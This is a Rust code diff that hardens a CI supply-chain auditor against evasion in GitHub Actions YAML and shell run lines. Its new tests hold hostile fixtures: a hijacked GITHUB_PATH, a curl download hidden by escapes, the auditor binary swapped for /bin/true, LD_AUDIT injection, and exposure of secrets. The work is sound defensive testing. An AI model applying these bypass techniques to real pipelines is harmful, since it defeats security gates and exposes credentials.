@@ -1492,6 +1492,8 @@ fn audit_local_action_file(
     let mut in_block_scalar: Option<(usize, bool)> = None;
     let mut run_ctl = ShellControlState::default();
     let mut in_env_block_indent: Option<usize> = None;
+    let mut pending_checkout: Option<PendingCheckout> = None;
+    let mut block_expr_state = false;
     let mut saw_using_composite = false;
     let mut saw_using = false;
     for (idx, raw) in text.lines().enumerate() {
@@ -1503,6 +1505,11 @@ fn audit_local_action_file(
         let indent = raw.len() - raw.trim_start_matches(' ').len();
         if let Some((b_indent, is_run_block)) = in_block_scalar {
             if raw.trim().is_empty() || indent > b_indent {
+                if has_secrets_context_ref_state(raw.trim(), &mut block_expr_state) {
+                    errs.push(format!(
+                        "{rel}:{line_no}: `secrets.*` reference is forbidden in local actions"
+                    ));
+                }
                 if is_run_block {
                     let mut dummy_rev = false;
                     let mut dummy_supply = false;
@@ -1526,11 +1533,31 @@ fn audit_local_action_file(
         if trimmed.is_empty() {
             continue;
         }
+        let decoded_line = decode_yaml_double_quoted_line(trimmed);
+        if has_secrets_context_ref(trimmed) || has_secrets_context_ref(&decoded_line) {
+            errs.push(format!(
+                "{rel}:{line_no}: `secrets.*` reference is forbidden in local actions"
+            ));
+        }
+        if matches!(trimmed, "---" | "...") || trimmed.starts_with('?') {
+            errs.push(format!(
+                "{rel}:{line_no}: multi-doc or complex-key YAML `{trimmed}` is not allowed"
+            ));
+            continue;
+        }
+        if let Some(pc) = &pending_checkout {
+            if indent < pc.step_indent
+                || (indent == pc.step_indent && (trimmed == "-" || trimmed.starts_with("- ")))
+            {
+                finalize_checkout(&rel, &mut pending_checkout, errs);
+            }
+        }
         if let Some(e_indent) = in_env_block_indent {
             if indent <= e_indent {
                 in_env_block_indent = None;
             }
         }
+        let is_step_dash = trimmed == "-" || trimmed.starts_with("- ");
         let mut cur = trimmed;
         while cur == "-" || cur.starts_with("- ") {
             cur = cur[1..].trim();
@@ -1541,11 +1568,32 @@ fn audit_local_action_file(
             ));
         }
         cur = strip_yaml_node_props(cur);
+        let decoded_cur = decode_yaml_double_quoted_line(cur);
         let mut line_kvs = Vec::new();
         let mut starts_block: Option<bool> = None;
         if cur.starts_with('{') {
-            collect_yaml_flow_kvs(cur, &rel, line_no, &mut line_kvs, errs);
-        } else if let Some((k, v)) = split_yaml_kv(cur) {
+            if is_step_dash {
+                errs.push(format!(
+                    "{rel}:{line_no}: flow-mapping step `{cur}` is not allowed in local actions"
+                ));
+            }
+            collect_yaml_flow_kvs(&decoded_cur, &rel, line_no, &mut line_kvs, errs);
+        } else if let Some((k, v)) = split_yaml_kv(&decoded_cur) {
+            let raw_key_part = cur.split(':').next().unwrap_or("").trim();
+            if raw_key_part.starts_with('"')
+                || raw_key_part.starts_with('\'')
+                || cur[..cur.find(':').unwrap_or(0)].ends_with(' ')
+            {
+                errs.push(format!(
+                    "{rel}:{line_no}: non-canonical quoted or spaced YAML key `{raw_key_part}` is not allowed"
+                ));
+            }
+            if k == "<<" {
+                errs.push(format!(
+                    "{rel}:{line_no}: YAML merge key `<<` is not allowed in local actions"
+                ));
+                continue;
+            }
             if v.starts_with('{') {
                 collect_yaml_flow_kvs(&v, &rel, line_no, &mut line_kvs, errs);
             } else if k != "uses" && k != "image" && is_yaml_block_scalar_header(&v) {
@@ -1560,7 +1608,29 @@ fn audit_local_action_file(
         }
         for (k, v) in line_kvs {
             if k == "uses" {
-                verify_uses_target(root, &rel, line_no, &v, visited, errs);
+                let is_checkout = verify_uses_target(root, &rel, line_no, &v, visited, errs);
+                if is_checkout {
+                    finalize_checkout(&rel, &mut pending_checkout, errs);
+                    pending_checkout = Some(PendingCheckout {
+                        step_indent: indent,
+                        line_no,
+                        saw_persist_false: false,
+                    });
+                }
+            } else if k == "persist-credentials" {
+                if let Some(pc) = &mut pending_checkout {
+                    if v.trim() == "false" {
+                        pc.saw_persist_false = true;
+                    } else {
+                        errs.push(format!(
+                            "{rel}:{line_no}: `actions/checkout` must set boolean `persist-credentials: false` (got `{v}`)"
+                        ));
+                    }
+                }
+            } else if k == "path" && pending_checkout.is_some() && !is_repo_root_working_dir(&v) {
+                errs.push(format!(
+                    "{rel}:{line_no}: non-root `actions/checkout` `path: {v}` is forbidden in local actions"
+                ));
             } else if k == "image" {
                 let img = unquote_yaml_scalar(&v);
                 if img != "docker" && !img.starts_with("Dockerfile") && !is_digest_pinned_image(&v)
@@ -1617,7 +1687,7 @@ fn audit_local_action_file(
                         "{rel}:{line_no}: scalar `env: {v}` is forbidden in local actions"
                     ));
                 }
-            } else if (in_env_block_indent.is_some() || cur.contains("env:"))
+            } else if (in_env_block_indent.is_some() || decoded_cur.contains("env:"))
                 && is_sensitive_gate_env_var(&k)
             {
                 errs.push(format!(
@@ -1628,8 +1698,10 @@ fn audit_local_action_file(
         if let Some(is_run) = starts_block {
             in_block_scalar = Some((indent, is_run));
             run_ctl = ShellControlState::default();
+            block_expr_state = false;
         }
     }
+    finalize_checkout(&rel, &mut pending_checkout, errs);
     if !saw_using || !saw_using_composite {
         errs.push(format!(
             "{rel}: local action must declare `runs.using: composite` (unauditable local actions are forbidden)"
@@ -1950,6 +2022,151 @@ fn normalize_ifs_separators(line: &str) -> String {
         i += ch_len;
     }
     out
+}
+
+/// 알려진 리터럴 변수들의 다중 보간(`$a$b`, `${a}PATH` 등)을 정적으로 전개한다.
+fn expand_known_var_refs(value: &str, known_vars: &BTreeMap<String, String>) -> Option<String> {
+    if value.contains('`') || value.contains("$(") || value.contains("${{") {
+        return None;
+    }
+    let mut out = String::with_capacity(value.len());
+    let bytes = value.as_bytes();
+    let mut i = 0usize;
+    while i < bytes.len() {
+        if bytes[i] == b'$' {
+            if bytes.get(i + 1) == Some(&b'{') {
+                let end = value[i + 2..].find('}')? + i + 2;
+                let vname = &value[i + 2..end];
+                if vname.is_empty() || !vname.chars().all(|c| c == '_' || c.is_ascii_alphanumeric())
+                {
+                    return None;
+                }
+                out.push_str(known_vars.get(vname)?);
+                i = end + 1;
+            } else {
+                let mut j = i + 1;
+                while j < bytes.len() && (bytes[j] == b'_' || bytes[j].is_ascii_alphanumeric()) {
+                    j += 1;
+                }
+                if j == i + 1 {
+                    return None;
+                }
+                let vname = &value[i + 1..j];
+                out.push_str(known_vars.get(vname)?);
+                i = j;
+            }
+        } else {
+            let ch = value[i..].chars().next()?;
+            out.push(ch);
+            i += ch.len_utf8();
+        }
+    }
+    Some(out)
+}
+
+/// `command -p`·`builtin --`·`env`·`nice`·`nohup`·`time`·`stdbuf`·`timeout` 등 투명 실행 래퍼를 벗겨
+/// 실제 실행되는 명령어와 꼬리 인자를 돌려준다 (`command -v`/`-V` 경로 조회는 실행 래퍼가 아니므로 제외).
+fn unwrap_exec_command_words(words: &[String]) -> Option<(&str, &str, &[String])> {
+    let mut i = 0usize;
+    while i < words.len() {
+        let w = words[i].as_str();
+        let base = w.rsplit('/').next().unwrap_or(w);
+        match base {
+            "builtin" => {
+                i += 1;
+                if i < words.len() && words[i] == "--" {
+                    i += 1;
+                }
+            }
+            "command" => {
+                let mut j = i + 1;
+                let mut lookup_only = false;
+                while j < words.len() && words[j].starts_with('-') {
+                    let flag = words[j].as_str();
+                    if flag == "--" {
+                        j += 1;
+                        break;
+                    }
+                    if flag[1..].chars().any(|c| c == 'v' || c == 'V') {
+                        lookup_only = true;
+                        break;
+                    }
+                    j += 1;
+                }
+                if lookup_only {
+                    break;
+                }
+                i = j;
+            }
+            "env" => {
+                i += 1;
+                while i < words.len() {
+                    let arg = words[i].as_str();
+                    if arg == "--" {
+                        i += 1;
+                        break;
+                    }
+                    if matches!(
+                        arg,
+                        "-u" | "-C" | "-S" | "--unset" | "--chdir" | "--split-string"
+                    ) {
+                        i = (i + 2).min(words.len());
+                        continue;
+                    }
+                    if arg.starts_with('-') || arg.contains('=') {
+                        i += 1;
+                        continue;
+                    }
+                    break;
+                }
+            }
+            "nice" | "nohup" | "time" | "stdbuf" | "setsid" => {
+                i += 1;
+                while i < words.len() {
+                    let arg = words[i].as_str();
+                    if arg == "--" {
+                        i += 1;
+                        break;
+                    }
+                    if base == "nice" && arg == "-n" {
+                        i = (i + 2).min(words.len());
+                        continue;
+                    }
+                    if arg.starts_with('-') {
+                        i += 1;
+                        continue;
+                    }
+                    break;
+                }
+            }
+            "timeout" => {
+                i += 1;
+                while i < words.len() {
+                    let arg = words[i].as_str();
+                    if arg == "--" {
+                        i += 1;
+                        break;
+                    }
+                    if matches!(arg, "-k" | "-s" | "--kill-after" | "--signal") {
+                        i = (i + 2).min(words.len());
+                        continue;
+                    }
+                    if arg.starts_with('-') {
+                        i += 1;
+                        continue;
+                    }
+                    break;
+                }
+                if i < words.len() {
+                    i += 1;
+                }
+            }
+            _ => break,
+        }
+    }
+    let bcmd = words.get(i).map(String::as_str)?;
+    let bcmd_base = bcmd.rsplit('/').next().unwrap_or(bcmd);
+    Some((bcmd, bcmd_base, &words[i + 1..]))
 }
 
 /// 토큰 안의 `$VAR`/`${VAR...}`/`${!VAR}` 참조 변수 이름들을 수집한다.
@@ -2479,15 +2696,7 @@ fn audit_ci_run_script_line(
                     // 리터럴 조립 추적: `f=GITHUB_P; f+=ATH`처럼 조각으로 만든
                     // 민감 대상 이름을 조립 완성 시점에 거부한다.
                     if value.contains('$') || value.contains('`') {
-                        let refs = var_refs_in_token(value);
-                        let known = if refs.len() == 1
-                            && (value == format!("${}", refs[0])
-                                || value == format!("${{{}}}", refs[0]))
-                        {
-                            ctl.var_values.get(&refs[0]).cloned()
-                        } else {
-                            None
-                        };
+                        let known = expand_known_var_refs(value, &ctl.var_values);
                         match known {
                             Some(v) => {
                                 if append {
@@ -2619,13 +2828,45 @@ fn audit_ci_run_script_line(
             continue;
         }
 
-        let mut base_idx = 0usize;
-        while base_idx < words.len() && matches!(words[base_idx].as_str(), "builtin" | "command") {
-            base_idx += 1;
+        // `env -C /tmp`·`env --chdir` 및 `env $c=...` 간접 환경변수 덮어쓰기도 차단한다.
+        for (wi, w) in words.iter().enumerate() {
+            if w.rsplit('/').next().unwrap_or(w.as_str()) == "env" {
+                for arg in &words[wi + 1..] {
+                    if arg == "--" {
+                        break;
+                    }
+                    if matches!(arg.as_str(), "-C" | "-S" | "--chdir" | "--split-string")
+                        || arg.starts_with("--chdir=")
+                        || arg.starts_with("--split-string=")
+                    {
+                        if strict_persistent {
+                            errs.push(format!(
+                                "{name}:{line_no}: `env {arg}` directory/command indirection is forbidden"
+                            ));
+                        }
+                        ctl.hijacked_reason
+                            .get_or_insert_with(|| format!("prior `env {arg}` override"));
+                    } else if let Some((lhs, _)) = arg.split_once('=') {
+                        if lhs.contains('$') {
+                            if strict_persistent {
+                                errs.push(format!(
+                                    "{name}:{line_no}: indirect `env` variable assignment `{arg}` is forbidden"
+                                ));
+                            }
+                            ctl.hijacked_reason
+                                .get_or_insert_with(|| "prior indirect `env` override".into());
+                        } else if is_sensitive_gate_env_var(lhs) {
+                            ctl.hijacked_reason
+                                .get_or_insert_with(|| format!("prior `env {lhs}` override"));
+                        }
+                    } else if !arg.starts_with('-') {
+                        break;
+                    }
+                }
+            }
         }
-        if let Some(bcmd) = words.get(base_idx).map(String::as_str) {
-            let bcmd_base = bcmd.rsplit('/').next().unwrap_or(bcmd);
-            let tail = &words[base_idx + 1..];
+
+        if let Some((bcmd, bcmd_base, tail)) = unwrap_exec_command_words(words) {
             if matches!(
                 bcmd_base,
                 "exit"
@@ -2651,27 +2892,60 @@ fn audit_ci_run_script_line(
                 "export" | "unset" | "declare" | "typeset" | "local" | "readonly" | "let"
             ) && tail.iter().any(|w| {
                 let lhs = w.split('=').next().unwrap_or("");
-                is_sensitive_gate_env_var(lhs)
+                (!w.starts_with('-') && lhs.contains('$')) || is_sensitive_gate_env_var(lhs)
             }) {
+                if strict_persistent
+                    && tail.iter().any(|w| {
+                        !w.starts_with('-') && w.split('=').next().unwrap_or("").contains('$')
+                    })
+                {
+                    errs.push(format!(
+                        "{name}:{line_no}: indirect variable name in `{bcmd}` is forbidden"
+                    ));
+                }
                 let reason = format!("prior `{bcmd}` environment mutation");
                 ctl.hijacked_reason.get_or_insert(reason);
             } else if bcmd_base == "printf"
-                && (tail
-                    .windows(2)
-                    .any(|pair| pair[0] == "-v" && is_sensitive_gate_env_var(&pair[1]))
-                    || tail.iter().any(|w| {
-                        w.strip_prefix("-v")
-                            .is_some_and(|rest| !rest.is_empty() && is_sensitive_gate_env_var(rest))
-                    }))
+                && (tail.windows(2).any(|pair| {
+                    pair[0] == "-v"
+                        && (pair[1].contains('$') || is_sensitive_gate_env_var(&pair[1]))
+                }) || tail.iter().any(|w| {
+                    w.strip_prefix("-v").is_some_and(|rest| {
+                        !rest.is_empty() && (rest.contains('$') || is_sensitive_gate_env_var(rest))
+                    })
+                }))
             {
+                if strict_persistent
+                    && (tail
+                        .windows(2)
+                        .any(|pair| pair[0] == "-v" && pair[1].contains('$'))
+                        || tail.iter().any(|w| {
+                            w.strip_prefix("-v")
+                                .is_some_and(|rest| !rest.is_empty() && rest.contains('$'))
+                        }))
+                {
+                    errs.push(format!(
+                        "{name}:{line_no}: indirect variable name in `printf -v` is forbidden"
+                    ));
+                }
                 let reason = "prior `printf -v` sensitive variable mutation".to_string();
                 ctl.hijacked_reason.get_or_insert(reason);
             } else if matches!(bcmd_base, "read" | "readarray" | "mapfile")
                 && tail.iter().any(|w| {
                     !w.starts_with('-')
-                        && is_sensitive_gate_env_var(w.split('=').next().unwrap_or(w))
+                        && (w.split('=').next().unwrap_or(w).contains('$')
+                            || is_sensitive_gate_env_var(w.split('=').next().unwrap_or(w)))
                 })
             {
+                if strict_persistent
+                    && tail.iter().any(|w| {
+                        !w.starts_with('-') && w.split('=').next().unwrap_or(w).contains('$')
+                    })
+                {
+                    errs.push(format!(
+                        "{name}:{line_no}: indirect variable name in `{bcmd}` is forbidden"
+                    ));
+                }
                 let reason = format!("prior `{bcmd}` sensitive variable mutation");
                 ctl.hijacked_reason.get_or_insert(reason);
             } else if matches!(
@@ -2685,15 +2959,9 @@ fn audit_ci_run_script_line(
                 ctl.hijacked_reason.get_or_insert(reason);
             }
         }
-        // --- Round 5: 지속 변조·간접 변이의 일반 규칙 ---
+        // --- Round 5/6: 지속 변조·간접 변이의 일반 규칙 ---
         {
-            let mut b_idx = 0usize;
-            while b_idx < words.len() && matches!(words[b_idx].as_str(), "builtin" | "command") {
-                b_idx += 1;
-            }
-            if let Some(bcmd) = words.get(b_idx).map(String::as_str) {
-                let bcmd_base = bcmd.rsplit('/').next().unwrap_or(bcmd);
-                let tail = &words[b_idx + 1..];
+            if let Some((bcmd, bcmd_base, tail)) = unwrap_exec_command_words(words) {
                 let is_cargo_install =
                     bcmd_base == "cargo" && tail.first().map(String::as_str) == Some("install");
                 // 간접 명령어(`$c /tmp`, `cd${x}/tmp`류)는 정적 감사를 우회한다.
@@ -3482,7 +3750,8 @@ fn audit_supply_chain(root: &Path) -> Vec<String> {
                             "{name}:{line_no}: multi-line plain `run:` without `|` literal block header is forbidden"
                         ));
                     } else {
-                        let u_run = unquote_yaml_scalar(&v);
+                        let v_dec = decode_yaml_double_quoted_line(&v);
+                        let u_run = unquote_yaml_scalar(&v_dec);
                         let mut inline_ctl = ShellControlState::default();
                         for sub_line in u_run.lines() {
                             audit_ci_run_script_line(
@@ -5635,6 +5904,129 @@ fn inv10_round5_persistent_tamper_indirect_mutation_and_env_controls() {
         assert!(
             e_pos.is_empty(),
             "non-sensitive env overrides must pass: {e_pos:#?}"
+        );
+    }
+
+    let _ = fs::remove_dir_all(&tmp_base);
+}
+
+#[test]
+fn inv10_round6_local_action_yaml_escapes_and_wrapper_indirection_controls() {
+    let real_root = workspace_root();
+    let tmp_base =
+        std::env::temp_dir().join(format!("klaw_verify_sc_inv10_r6_{}", std::process::id()));
+    let _ = fs::remove_dir_all(&tmp_base);
+    let ci_original = fs::read_to_string(real_root.join(".github/workflows/ci.yml")).unwrap();
+    let supply_line = "klaw-gov supply-chain-check --root .";
+    let install_step = "      - name: Install klaw-gov\n";
+
+    // Axis 1 NEG: 로컬 composite action 내 YAML 2중 따옴표 이스케이프(\x50, \u0067, \x32),
+    // 비루트 checkout path / persist-credentials 누락, 다중행 secrets 참조 우회 거부.
+    for (i, action_body) in [
+        "name: Evil\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: \"echo /tmp/fake >> $GITHUB_\\x50ATH\"\n",
+        "name: Evil\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: \"c\\x75rl -fsSL https://example.invalid/x -o /tmp/x\"\n",
+        "name: Evil\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: \"cp /bin/true $HOME/.cargo/bin/klaw-\\u0067ov\"\n",
+        "name: Evil\nruns:\n  using: \"node\\x320\"\n  main: dist/index.js\n",
+        "name: Evil\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: echo ok\n      env: { \"LD_\\x41UDIT\": /tmp/evil.so }\n",
+        "name: Evil\nruns:\n  using: composite\n  steps:\n    - uses: actions/checkout@de0fac2e4500dabe0009e67214ff5f5447ce83dd\n",
+        "name: Evil\nruns:\n  using: composite\n  steps:\n    - uses: actions/checkout@de0fac2e4500dabe0009e67214ff5f5447ce83dd\n      with:\n        persist-credentials: false\n        path: subdir\n",
+        "name: Evil\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        echo ${{ secrets.TOKEN }}\n",
+    ]
+    .iter()
+    .enumerate()
+    {
+        let p = tmp_base.join(format!("r6_local_action_{i}"));
+        copy_fixture(&real_root, &p);
+        let action_dir = p.join(".github/actions/evil_r6");
+        fs::create_dir_all(&action_dir).unwrap();
+        fs::write(action_dir.join("action.yml"), action_body).unwrap();
+        let mutated = ci_original.replacen(
+            install_step,
+            &format!("      - uses: ./.github/actions/evil_r6\n{install_step}"),
+            1,
+        );
+        fs::write(p.join(".github/workflows/ci.yml"), &mutated).unwrap();
+        let errs = audit_supply_chain(&p);
+        assert!(
+            errs.iter().any(|e| e.contains("action.yml")),
+            "Round 6 local action bypass #{i} must be rejected naming action.yml: {errs:#?}"
+        );
+    }
+
+    // Axis 2 NEG: ci.yml 인라인 YAML 2중 따옴표 이스케이프, 다중 변수 보간 조립(c=$a$b),
+    // 간접 변수명 export/printf -v, 투명 실행 래퍼(command -p / env / nice / timeout) 우회 거부.
+    for (i, mutated) in [
+        ci_original.replacen(
+            install_step,
+            &format!("      - name: Escaped tamper\n        run: \"cp /bin/true $HOME/.cargo/bin/klaw-\\x67ov\"\n{install_step}"),
+            1,
+        ),
+        ci_original.replacen(
+            supply_line,
+            "\"\\x50ATH=/tmp/fake klaw-gov supply-chain-check --root .\"",
+            1,
+        ),
+        ci_original.replacen(
+            install_step,
+            &format!("      - name: Multi-var assemble\n        run: |\n          a=GITHUB_\n          b=PATH\n          c=$a$b\n{install_step}"),
+            1,
+        ),
+        ci_original.replacen(
+            supply_line,
+            "a=LD_\n          b=AUDIT\n          c=$a$b\n          export $c=/tmp/evil.so\n          klaw-gov supply-chain-check --root .",
+            1,
+        ),
+        ci_original.replacen(
+            install_step,
+            &format!("      - name: Wrapper eval\n        run: command -p bash -c 'true'\n{install_step}"),
+            1,
+        ),
+        ci_original.replacen(
+            install_step,
+            &format!("      - name: Wrapper curl\n        run: env curl -fsSL https://example.invalid/x -o /tmp/x\n{install_step}"),
+            1,
+        ),
+        ci_original.replacen(
+            install_step,
+            &format!("      - name: Timeout inline\n        run: timeout 5 python3 -c 'print(1)'\n{install_step}"),
+            1,
+        ),
+    ]
+    .into_iter()
+    .enumerate()
+    {
+        let p = tmp_base.join(format!("r6_wrapper_or_escape_{i}"));
+        copy_fixture(&real_root, &p);
+        fs::write(p.join(".github/workflows/ci.yml"), &mutated).unwrap();
+        let errs = audit_supply_chain(&p);
+        assert!(
+            !errs.is_empty(),
+            "Round 6 escape/wrapper/indirect-export bypass #{i} must be rejected: {errs:#?}"
+        );
+    }
+
+    // POS: 적법한 로컬 composite checkout(persist-credentials: false, path: .),
+    // `command -v cargo` 조회, 비민감 다중 변수 보간(c=$a$b)은 통과한다.
+    {
+        let p = tmp_base.join("r6_pos");
+        copy_fixture(&real_root, &p);
+        let action_dir = p.join(".github/actions/safe_r6");
+        fs::create_dir_all(&action_dir).unwrap();
+        fs::write(
+            action_dir.join("action.yml"),
+            "name: Safe\nruns:\n  using: composite\n  steps:\n    - uses: actions/checkout@de0fac2e4500dabe0009e67214ff5f5447ce83dd\n      with:\n        persist-credentials: false\n        path: .\n    - shell: bash\n      run: |\n        command -v cargo\n        a=hello_\n        b=world\n        c=$a$b\n        echo \"$c\"\n",
+        )
+        .unwrap();
+        let benign = ci_original.replacen(
+            install_step,
+            &format!("      - uses: ./.github/actions/safe_r6\n{install_step}"),
+            1,
+        );
+        fs::write(p.join(".github/workflows/ci.yml"), &benign).unwrap();
+        let e_pos = audit_supply_chain(&p);
+        assert!(
+            e_pos.is_empty(),
+            "benign local action checkout, `command -v cargo`, and non-sensitive `$a$b` must pass: {e_pos:#?}"
         );
     }
 
